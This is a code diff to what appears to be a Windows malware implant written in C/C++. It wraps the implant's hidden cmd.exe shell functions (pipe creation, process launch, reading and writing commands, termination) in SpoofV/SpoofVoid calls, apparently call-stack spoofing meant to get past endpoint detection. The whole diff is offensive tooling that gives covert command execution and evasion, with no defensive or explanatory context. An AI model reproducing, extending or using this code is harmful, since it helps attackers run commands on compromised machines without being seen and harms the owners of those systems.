@@ -3,6 +3,7 @@
 #include "api_resolver/resolver.h"
 #include "crt/vector.h"
 #include "crt/mymemory.h"
+#include "evasion/spoof/spoof_beacon.h"
 
 typedef BOOL   (WINAPI* fnCreatePipe)(PHANDLE, PHANDLE, LPSECURITY_ATTRIBUTES, DWORD);
 typedef BOOL   (WINAPI* fnReadFile)(HANDLE, LPVOID, DWORD, LPDWORD, LPOVERLAPPED);
@@ -90,15 +91,15 @@ bool ShellStart() {
 
     HANDLE inRead = NULL, inWrite = NULL, outRead = NULL, outWrite = NULL;
 
-    if (!A.CreatePipe(&inRead, &inWrite, &sa, 0)) {  return false; }
-    if (!A.CreatePipe(&outRead, &outWrite, &sa, 0)) {
-        A.CloseHandle(inRead);
-        A.CloseHandle(inWrite);
+    if (!(BOOL)SpoofV(A.CreatePipe, &inRead, &inWrite, &sa, 0)) {  return false; }
+    if (!(BOOL)SpoofV(A.CreatePipe, &outRead, &outWrite, &sa, 0)) {
+        (void)SpoofV(A.CloseHandle, inRead);
+        (void)SpoofV(A.CloseHandle, inWrite);
                 return false;
     }
 
-    A.SetHandleInformation(inWrite, HANDLE_FLAG_INHERIT, 0);
-    A.SetHandleInformation(outRead, HANDLE_FLAG_INHERIT, 0);
+    (void)SpoofV(A.SetHandleInformation, inWrite, HANDLE_FLAG_INHERIT, 0);
+    (void)SpoofV(A.SetHandleInformation, outRead, HANDLE_FLAG_INHERIT, 0);
 
     STARTUPINFOA si = { 0 };
     si.cb          = sizeof(si);
@@ -111,28 +112,28 @@ bool ShellStart() {
     PROCESS_INFORMATION pi = { 0 };
 
     char cmdline[] = "cmd.exe";
-    if (!A.CreateProcessA(NULL, cmdline, NULL, NULL, TRUE,
-                          CREATE_NO_WINDOW, NULL, NULL, &si, &pi)) {
-                A.CloseHandle(inRead);  A.CloseHandle(inWrite);
-        A.CloseHandle(outRead); A.CloseHandle(outWrite);
+    if (!(BOOL)SpoofV(A.CreateProcessA, NULL, cmdline, NULL, NULL, TRUE,
+                      CREATE_NO_WINDOW, NULL, NULL, &si, &pi)) {
+                (void)SpoofV(A.CloseHandle, inRead);  (void)SpoofV(A.CloseHandle, inWrite);
+        (void)SpoofV(A.CloseHandle, outRead); (void)SpoofV(A.CloseHandle, outWrite);
         return false;
     }
 
-    A.CloseHandle(inRead);
-    A.CloseHandle(outWrite);
-    A.CloseHandle(pi.hThread);
+    (void)SpoofV(A.CloseHandle, inRead);
+    (void)SpoofV(A.CloseHandle, outWrite);
+    (void)SpoofV(A.CloseHandle, pi.hThread);
 
     g_shellProc    = pi.hProcess;
     g_shellInWrite = inWrite;
     g_shellOutRead = outRead;
 
-    A.Sleep(300);
+    SpoofVoid(A.Sleep, 300);
     MyString banner;
     ShellRead(banner);
 
     static const char setprompt[] = "prompt __EOL__$G\r\n";
     ShellWrite(setprompt, sizeof(setprompt) - 1);
-    A.Sleep(200);
+    SpoofVoid(A.Sleep, 200);
     MyString tmp;
     ShellRead(tmp);
 
@@ -142,7 +143,7 @@ bool ShellStart() {
 bool ShellWrite(const char* cmd, usize len) {
     if (!g_shellInWrite) {  return false; }
     DWORD written = 0;
-    BOOL ok = A.WriteFile(g_shellInWrite, cmd, (DWORD)len, &written, NULL);
+    BOOL ok = (BOOL)SpoofV(A.WriteFile, g_shellInWrite, cmd, (DWORD)len, &written, NULL);
         return ok != 0;
 }
 
@@ -156,12 +157,12 @@ bool ShellRead(MyString& out) {
 
     for (;;) {
         avail = 0;
-        if (!A.PeekNamedPipe(g_shellOutRead, NULL, 0, NULL, &avail, NULL))
+        if (!(BOOL)SpoofV(A.PeekNamedPipe, g_shellOutRead, NULL, 0, NULL, &avail, NULL))
             break;
         if (avail == 0)
             break;
         DWORD want = avail > sizeof(tmp) ? sizeof(tmp) : avail;
-        if (!A.ReadFile(g_shellOutRead, tmp, want, &n, NULL))
+        if (!(BOOL)SpoofV(A.ReadFile, g_shellOutRead, tmp, want, &n, NULL))
             break;
         acc.append((const BYTE*)tmp, n);
         got = true;
@@ -180,7 +181,7 @@ bool ShellExec(const char* cmd, usize len, MyString& out) {
     if (!ShellWrite(cmd, len)) return false;
 
     for (int i = 0; i < 300; i++) {
-        A.Sleep(200);
+        SpoofVoid(A.Sleep, 200);
         MyString chunk;
         if (ShellRead(chunk)) {
             out.append(chunk);
@@ -200,16 +201,16 @@ bool ShellExec(const char* cmd, usize len, MyString& out) {
 
 bool ShellIsRunning() {
     if (!g_shellProc) return false;
-    return A.WaitForSingleObject(g_shellProc, 0) != WAIT_OBJECT_0;
+    return (DWORD)SpoofV(A.WaitForSingleObject, g_shellProc, 0) != WAIT_OBJECT_0;
 }
 
 void ShellStop() {
         if (!g_shellProc) {  return; }
 
-    A.TerminateProcess(g_shellProc, 0);
-    A.CloseHandle(g_shellProc);
+    (void)SpoofV(A.TerminateProcess, g_shellProc, 0);
+    (void)SpoofV(A.CloseHandle, g_shellProc);
     g_shellProc = NULL;
 
-    if (g_shellInWrite) { A.CloseHandle(g_shellInWrite); g_shellInWrite = NULL; }
-    if (g_shellOutRead) { A.CloseHandle(g_shellOutRead); g_shellOutRead = NULL; }
+    if (g_shellInWrite) { (void)SpoofV(A.CloseHandle, g_shellInWrite); g_shellInWrite = NULL; }
+    if (g_shellOutRead) { (void)SpoofV(A.CloseHandle, g_shellOutRead); g_shellOutRead = NULL; }
     }
